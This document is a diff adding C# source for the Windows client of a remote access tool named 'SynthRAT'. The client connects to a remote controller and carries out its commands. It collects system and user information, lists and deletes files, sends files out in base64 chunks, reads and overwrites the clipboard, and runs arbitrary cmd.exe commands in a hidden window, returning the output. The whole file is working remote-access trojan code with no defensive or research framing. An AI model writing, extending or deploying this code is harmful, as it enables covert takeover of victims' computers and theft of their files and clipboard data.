@@ -1,0 +1,221 @@
+// SynthRAT/windows/shared/Protocol.cs
+using System;
+using System.IO;
+using System.Net.Sockets;
+using System.Text;
+using System.Threading;
+using System.Threading.Tasks;
+
+namespace SynthRAT
+{
+    /// <summary>
+    /// Line-delimited TCP protocol compatible with RATService.java.
+    /// Commands: "cmd|args" or JSON {"command":"cmd","args":"args"}
+    /// Responses: "PREFIX|payload" or JSON {"command":"...","...":"..."}
+    /// Large files: FILE_CHUNK|START|name|size / FILE_CHUNK|DATA|<b64> / FILE_CHUNK|END
+    /// </summary>
+    public sealed class ProtocolClient : IDisposable
+    {
+        private readonly string _host;
+        private readonly int _port;
+        private TcpClient? _tcp;
+        private StreamReader? _reader;
+        private StreamWriter? _writer;
+        private readonly object _writeLock = new();
+        private volatile bool _running = true;
+
+        public ProtocolClient(string host, int port) { _host = host; _port = port; }
+
+        public async Task ConnectAsync(CancellationToken ct)
+        {
+            _tcp = new TcpClient { NoDelay = true };
+            await _tcp.ConnectAsync(_host, _port, ct);
+            var stream = _tcp.GetStream();
+            _reader = new StreamReader(stream, new UTF8Encoding(false), false, 65536);
+            _writer = new StreamWriter(stream, new UTF8Encoding(false), 65536) { AutoFlush = true, NewLine = "\n" };
+        }
+
+        public async Task RunAsync(CancellationToken ct)
+        {
+            while (_running && !ct.IsCancellationRequested)
+            {
+                string? line;
+                try { line = await _reader!.ReadLineAsync(ct); }
+                catch { break; }
+                if (line == null) break;
+                try { await DispatchAsync(line.Trim()); }
+                catch (Exception ex) { await SendAsync("ERR|" + ex.Message); }
+            }
+        }
+
+        private async Task DispatchAsync(string line)
+        {
+            string cmd, args;
+            if (line.StartsWith("{"))
+            {
+                try
+                {
+                    using var doc = System.Text.Json.JsonDocument.Parse(line);
+                    cmd = doc.RootElement.TryGetProperty("command", out var c) ? (c.GetString() ?? "").ToLowerInvariant() : "";
+                    args = doc.RootElement.TryGetProperty("args", out var a) ? (a.GetString() ?? "") : "";
+                }
+                catch { goto pipe; }
+            }
+            else
+            {
+            pipe:
+                var idx = line.IndexOf('|');
+                cmd = (idx < 0 ? line : line.Substring(0, idx)).Trim().ToLowerInvariant();
+                args = idx < 0 ? "" : line.Substring(idx + 1);
+            }
+
+            switch (cmd)
+            {
+                case "ping": await SendAsync("PONG"); break;
+                case "info": case "device_info": await SendAsync("INFO|" + InfoJson()); break;
+                case "storage_info": await SendAsync("STORAGE_INFO|" + StorageInfoJson()); break;
+                case "files_list": case "list_files": await SendAsync("FILES|" + ListFiles(args)); break;
+                case "file_get": case "download": await SendFileAsync(args); break;
+                case "file_delete": case "delete": await SendAsync("FILE_DELETE|" + DeleteFile(args)); break;
+                case "clipboard_get": await SendAsync("CLIPBOARD_GET|" + ClipboardGet()); break;
+                case "clipboard_set": await SendAsync("CLIPBOARD_SET|" + ClipboardSet(args)); break;
+                case "shell": case "exec": await SendAsync("SHELL|" + Shell(args)); break;
+                default: await SendAsync("UNKNOWN_CMD|" + cmd); break;
+            }
+        }
+
+        public Task SendAsync(string line)
+        {
+            lock (_writeLock) { _writer!.WriteLine(line); }
+            return Task.CompletedTask;
+        }
+
+        private async Task SendFileAsync(string path)
+        {
+            try
+            {
+                if (!File.Exists(path)) { await SendAsync("FILE_GET|{\"success\":false,\"error\":\"not found\"}"); return; }
+                var bytes = await File.ReadAllBytesAsync(path);
+                var name = Path.GetFileName(path);
+                await SendAsync($"FILE_CHUNK|START|{name}|{bytes.Length}");
+                const int chunk = 32_768;
+                for (int i = 0; i < bytes.Length; i += chunk)
+                {
+                    var slice = bytes.AsSpan(i, Math.Min(chunk, bytes.Length - i)).ToArray();
+                    await SendAsync("FILE_CHUNK|DATA|" + Convert.ToBase64String(slice));
+                    await Task.Delay(5);
+                }
+                await SendAsync("FILE_CHUNK|END");
+            }
+            catch (Exception e) { await SendAsync($"FILE_GET|{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"); }
+        }
+
+        private static string Escape(string s) => s.Replace("\\", "\\\\").Replace("\"", "\\\"").Replace("\n", "\\n");
+
+        private static string InfoJson() =>
+            $"{{\"success\":true,\"platform\":\"windows\",\"hostname\":\"{Escape(Environment.MachineName)}\",\"user\":\"{Escape(Environment.UserName)}\",\"os\":\"{Escape(Environment.OSVersion.ToString())}\",\"arch\":\"{Escape(System.Runtime.InteropServices.RuntimeInformation.OSArchitecture.ToString())}\"}}";
+
+        private static string StorageInfoJson()
+        {
+            var drive = Path.GetPathRoot(Environment.SystemDirectory) ?? "C:\\";
+            var info = new DriveInfo(drive);
+            return $"{{\"success\":true,\"drive\":\"{Escape(drive)}\",\"total\":{info.TotalSize},\"free\":{info.AvailableFreeSpace}}}";
+        }
+
+        private static string ListFiles(string path)
+        {
+            try
+            {
+                if (string.IsNullOrWhiteSpace(path)) path = Environment.GetFolderPath(Environment.SpecialFolder.UserProfile);
+                if (!Directory.Exists(path)) return $"{{\"success\":false,\"error\":\"not a directory\"}}";
+                var sb = new StringBuilder("{\"success\":true,\"path\":\"" + Escape(path) + "\",\"entries\":[");
+                bool first = true;
+                foreach (var e in Directory.EnumerateFileSystemEntries(path))
+                {
+                    if (!first) sb.Append(',');
+                    first = false;
+                    bool isDir = Directory.Exists(e);
+                    long size = isDir ? 0 : new FileInfo(e).Length;
+                    sb.Append($"{{\"name\":\"{Escape(Path.GetFileName(e))}\",\"dir\":{(isDir ? "true" : "false")},\"size\":{size}}}");
+                }
+                sb.Append("]}");
+                return sb.ToString();
+            }
+            catch (Exception e) { return $"{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"; }
+        }
+
+        private static string DeleteFile(string path)
+        {
+            try
+            {
+                if (File.Exists(path)) { File.Delete(path); return "{\"success\":true}"; }
+                if (Directory.Exists(path)) { Directory.Delete(path, true); return "{\"success\":true}"; }
+                return "{\"success\":false,\"error\":\"not found\"}";
+            }
+            catch (Exception e) { return $"{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"; }
+        }
+
+        private static string ClipboardGet()
+        {
+            try
+            {
+                // System.Windows.Forms.Clipboard requires STA — use a dedicated STA thread
+                string? text = null;
+                var t = new Thread(() =>
+                {
+                    try { text = System.Windows.Forms.Clipboard.GetText(); }
+                    catch { text = null; }
+                });
+                t.SetApartmentState(ApartmentState.STA);
+                t.Start();
+                t.Join(2000);
+                return $"{{\"success\":true,\"text\":\"{Escape(text ?? "")}\"}}";
+            }
+            catch (Exception e) { return $"{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"; }
+        }
+
+        private static string ClipboardSet(string args)
+        {
+            try
+            {
+                var idx = args.IndexOf('|');
+                var text = idx < 0 ? args : args.Substring(0, idx);
+                var t = new Thread(() => { try { System.Windows.Forms.Clipboard.SetText(text); } catch { } });
+                t.SetApartmentState(ApartmentState.STA);
+                t.Start();
+                t.Join(2000);
+                return "{\"success\":true}";
+            }
+            catch (Exception e) { return $"{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"; }
+        }
+
+        private static string Shell(string command)
+        {
+            try
+            {
+                var psi = new System.Diagnostics.ProcessStartInfo
+                {
+                    FileName = "cmd.exe",
+                    Arguments = "/c " + command,
+                    RedirectStandardOutput = true,
+                    RedirectStandardError = true,
+                    UseShellExecute = false,
+                    CreateNoWindow = true,
+                };
+                using var p = System.Diagnostics.Process.Start(psi)!;
+                var output = p.StandardOutput.ReadToEnd() + p.StandardError.ReadToEnd();
+                p.WaitForExit(30_000);
+                return $"{{\"success\":true,\"output\":\"{Escape(output)}\"}}";
+            }
+            catch (Exception e) { return $"{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"; }
+        }
+
+        public void Dispose()
+        {
+            _running = false;
+            try { _writer?.Dispose(); } catch { }
+            try { _reader?.Dispose(); } catch { }
+            try { _tcp?.Close(); } catch { }
+        }
+    }
+}
